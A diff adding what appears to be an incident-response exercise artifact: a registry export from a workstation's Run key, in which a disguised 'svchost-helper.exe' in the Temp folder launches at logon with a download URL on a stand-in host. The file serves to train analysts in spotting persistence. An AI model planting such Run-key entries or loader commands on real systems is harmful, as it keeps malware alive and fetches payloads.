@@ -1,0 +1,11 @@
+# source: Host analysis (registry export from WKS-CORP-14)
+# how: reg export "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" run.reg
+# finds: Raj (Corporate IT), board #1
+# when: T+0040
+# note: the loader wrote a Run key so it survives logon
+
+Windows Registry Editor Version 5.00
+
+[HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Run]
+"VesselSync"="C:\\Users\\j.harbor\\AppData\\Local\\Temp\\svchost-helper.exe /q https://cdn.vessel-tracking.example/update"
+"OneDrive"="\"C:\\Users\\j.harbor\\AppData\\Local\\Microsoft\\OneDrive\\OneDrive.exe\" /background"
